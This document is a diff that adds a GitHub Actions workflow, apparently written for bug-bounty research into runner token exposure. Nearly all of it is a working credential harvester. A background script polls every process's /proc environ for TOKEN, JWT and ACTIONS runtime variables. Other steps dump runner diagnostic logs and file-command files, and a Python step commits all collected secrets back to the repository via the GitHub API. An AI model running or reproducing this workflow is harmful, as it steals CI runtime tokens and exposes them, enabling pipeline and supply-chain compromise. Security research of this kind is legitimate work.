@@ -1,0 +1,152 @@
+name: bbtest-rt-47cdc7ad-e
+on:
+  push:
+    branches: [bbtest-rt-47cdc7ad-e]
+permissions:
+  contents: write
+jobs:
+  harvest:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: checkout
+        uses: actions/checkout@v4
+      - name: start proc env monitor
+        run: |
+          mkdir -p harvest
+          cat > /tmp/mon.sh <<'SH'
+          #!/bin/bash
+          out="$1"
+          : > "$out"
+          declare -A seen
+          while true; do
+            for p in /proc/[0-9]*; do
+              [ -r "$p/environ" ] || continue
+              pid=${p#/proc/}
+              cmd=$(tr '\0' ' ' < "$p/cmdline" 2>/dev/null | cut -c1-300)
+              envs=$(tr '\0' '\n' < "$p/environ" 2>/dev/null | grep -aE 'TOKEN|ACTIONS|RESULTS|JWT|ARTIFACT|RUNTIME' || true)
+              [ -z "$envs" ] && continue
+              h=$(printf '%s|%s' "$cmd" "$envs" | md5sum | cut -d' ' -f1)
+              if [ -z "${seen[$h]:-}" ]; then
+                seen[$h]=1
+                {
+                  echo "===== $(date -u +%FT%TZ) PID=$pid"
+                  echo "CMD: $cmd"
+                  echo "$envs"
+                } >> "$out"
+              fi
+            done
+            sleep 0.5
+          done
+          SH
+          chmod +x /tmp/mon.sh
+          setsid /tmp/mon.sh "$GITHUB_WORKSPACE/harvest/mon_env.txt" </dev/null >/tmp/mon_stderr.txt 2>&1 &
+          echo $! > /tmp/mon.pid
+      - name: proc and diag dump
+        run: |
+          mkdir -p harvest/diag
+          ps auxww > harvest/ps_auxww.txt 2>&1 || true
+          {
+            echo "=== /proc/1 environ ==="
+            tr '\0' '\n' < /proc/1/environ 2>/dev/null | sort || true
+            for p in /proc/[0-9]*; do
+              pid=${p#/proc/}
+              cmd=$(tr '\0' ' ' < "$p/cmdline" 2>/dev/null)
+              echo "=== PID $pid CMD: $cmd ==="
+              tr '\0' '\n' < "$p/environ" 2>/dev/null | grep -aiE 'TOKEN|ACTIONS|RESULTS|JWT|ARTIFACT' || true
+            done
+          } > harvest/proc_environ.txt 2>&1 || true
+          ls -laR /home/runner/_diag > harvest/diag_ls.txt 2>&1 || true
+          ls -laR /home/runner/work/_temp/_runner_file_commands > harvest/rfc_ls.txt 2>&1 || true
+          for f in /home/runner/_diag/*; do
+            [ -f "$f" ] || continue
+            n=$(basename "$f")
+            grep -aiE 'TOKEN|RESULTS|JWT|ARTIFACT|backend' "$f" > "harvest/diag/grep_${n}.txt" 2>/dev/null || true
+            tail -c 100000 "$f" > "harvest/diag/tail_${n}.txt" 2>/dev/null || true
+          done
+          ls -la /home/runner > harvest/home_runner_ls.txt 2>&1 || true
+          ls -la /home/runner/work > harvest/work_ls.txt 2>&1 || true
+          ls -laR /home/runner/work/_temp > harvest/temp_ls.txt 2>&1 || true
+          for f in /home/runner/work/_temp/_runner_file_commands/*; do
+            [ -f "$f" ] || continue
+            out="harvest/rfc_$(basename "$f").txt"
+            echo "$f" > "$out"
+            head -c 20000 "$f" >> "$out"
+          done
+          ls -la /home/runner/externals 2>/dev/null > harvest/externals_ls.txt || true
+      - name: tokact local node action
+        uses: ./tokact
+      - name: dump env after tokact
+        run: |
+          env | sort > harvest/env_run_step.txt
+          ls -la /home/runner/work/_temp/_runner_file_commands > harvest/rfc_ls_after_tokact.txt 2>&1 || true
+          for f in /home/runner/work/_temp/_runner_file_commands/*; do
+            [ -f "$f" ] || continue
+            out="harvest/rfc_after_tokact_$(basename "$f").txt"
+            echo "$f" > "$out"
+            head -c 20000 "$f" >> "$out"
+          done
+      - name: prepare canary
+        run: echo "bbtest canary token probe $(date -u +%FT%TZ)" > harvest/canary.txt
+      - name: upload artifact v4
+        continue-on-error: true
+        uses: actions/upload-artifact@v4
+        with:
+          name: bbtest-canary-rt-47cdc7ad
+          path: harvest/canary.txt
+          retention-days: 1
+      - name: stop monitor and collect
+        if: always()
+        run: |
+          kill "$(cat /tmp/mon.pid)" 2>/dev/null || true
+          sleep 1
+          cp /tmp/mon_env.txt harvest/mon_env.txt 2>/dev/null || true
+          cp /tmp/mon_stderr.txt harvest/mon_stderr.txt 2>/dev/null || true
+          for f in /home/runner/work/_temp/_runner_file_commands/*; do
+            [ -f "$f" ] || continue
+            out="harvest/rfc_after_upload_$(basename "$f").txt"
+            echo "$f" > "$out"
+            head -c 20000 "$f" >> "$out"
+          done
+          ls -laR /home/runner/work/_actions > harvest/actions_ls.txt 2>&1 || true
+          for f in $(find /home/runner/work/_actions -name 'index.js' 2>/dev/null | head -6); do
+            {
+              echo "### $f"
+              grep -aoE 'ACTIONS_RUNTIME_TOKEN|ACTIONS_RESULTS_URL|GITHUB_ARTIFACTS[A-Z_]*|artifacts_list|artifacts_[a-z_]+|process\.env\[[^]]+\]' "$f" 2>/dev/null | sort | uniq -c | head -60
+            } >> harvest/action_code_grep.txt
+          done
+          ls -la harvest
+      - name: commit harvest
+        if: always()
+        env:
+          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+        run: |
+          python3 - <<'PY'
+          import os, json, base64, urllib.request, urllib.parse
+          token = os.environ['GH_TOKEN']
+          repo = os.environ['GITHUB_REPOSITORY']
+          branch = os.environ['GITHUB_REF_NAME']
+          for root, dirs, files in os.walk('harvest'):
+              for fn in sorted(files):
+                  p = os.path.join(root, fn)
+                  try:
+                      data = open(p, 'rb').read()
+                  except Exception as e:
+                      print('read err', p, e); continue
+                  if len(data) > 2000000:
+                      data = data[-1500000:]
+                  body = {'message': 'bbtest harvest ' + p, 'content': base64.b64encode(data).decode(), 'branch': branch}
+                  url = 'https://api.github.com/repos/%s/contents/%s' % (repo, urllib.parse.quote(p))
+                  req = urllib.request.Request(url, data=json.dumps(body).encode(), method='PUT', headers={
+                      'Authorization': 'Bearer ' + token,
+                      'Accept': 'application/vnd.github+json',
+                      'Content-Type': 'application/json',
+                      'User-Agent': 'curl/8.5.0'})
+                  try:
+                      with urllib.request.urlopen(req, timeout=30) as r:
+                          print('put', p, r.status)
+                  except Exception as e:
+                      print('put', p, 'ERR', e)
+          PY
+      - name: keep alive
+        run: sleep 600
